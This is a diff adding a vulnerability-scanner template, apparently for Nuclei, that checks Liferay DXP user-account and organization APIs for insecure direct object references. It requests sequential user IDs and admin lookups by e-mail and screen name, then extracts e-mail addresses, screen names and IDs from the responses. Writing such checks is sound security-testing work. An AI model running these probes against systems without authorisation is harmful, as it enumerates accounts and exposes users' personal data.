@@ -1,0 +1,82 @@
+id: liferay-idor-user-accounts
+
+info:
+  name: Liferay DXP - IDOR em User Accounts API
+  author: pedroalmeida
+  severity: high
+  description: |
+    Testa vulnerabilidades de IDOR (Insecure Direct Object Reference) nos endpoints de user accounts.
+    Permite verificar se é possível acessar informações de outros usuários através da manipulação de IDs.
+  reference:
+    - https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/05-Authorization_Testing/04-Testing_for_Insecure_Direct_Object_References
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N
+    cvss-score: 6.5
+    cwe-id: CWE-IDOR
+  metadata:
+    verified: true
+    max-request: 10
+  tags: liferay,idor,api,user-disclosure,pii
+
+http:
+  - method: GET
+    path:
+      # Testar IDs sequenciais para IDOR
+      - "{{BaseURL}}/o/headless-admin-user/v1.0/user-accounts/20100"
+      - "{{BaseURL}}/o/headless-admin-user/v1.0/user-accounts/20101"
+      - "{{BaseURL}}/o/headless-admin-user/v1.0/user-accounts/20102"
+      - "{{BaseURL}}/o/headless-admin-user/v1.0/user-accounts/20103"
+      - "{{BaseURL}}/o/headless-admin-user/v1.0/user-accounts/20104"
+
+      # Testar método de obtenção por email (pode expor estrutura)
+      - "{{BaseURL}}/api/jsonws/user/get-user-by-email-address?companyId=20097&emailAddress=admin@localhost"
+      - "{{BaseURL}}/api/jsonws/user/get-user-by-screen-name?companyId=20097&screenName=admin"
+
+      # Testar endpoint de obtenção do próprio usuário (pode ter IDOR)
+      - "{{BaseURL}}/o/headless-admin-user/v1.0/my-user-account"
+
+      # Organizações
+      - "{{BaseURL}}/o/headless-admin-user/v1.0/organizations/20001"
+
+    stop-at-first-match: false
+
+    matchers-condition: and
+
+    matchers:
+      - type: status
+        status:
+          - 200
+
+      - type: word
+        part: body
+        words:
+          - '"id":'
+          - '"emailAddress"'
+          - '"name"'
+        condition: or
+
+      - type: word
+        part: header
+        words:
+          - "application/json"
+
+    extractors:
+      - type: json
+        name: user-data
+        part: body
+        json:
+          - '.id'
+          - '.emailAddress'
+          - '.name'
+          - '.screenName'
+          - '.userId'
+          - '.jobTitle'
+
+      - type: regex
+        name: sensitive-data
+        part: body
+        regex:
+          - '"emailAddress"\s*:\s*"([^"]+)"'
+          - '"screenName"\s*:\s*"([^"]+)"'
+          - '"id"\s*:\s*([0-9]+)'
+        group: 1
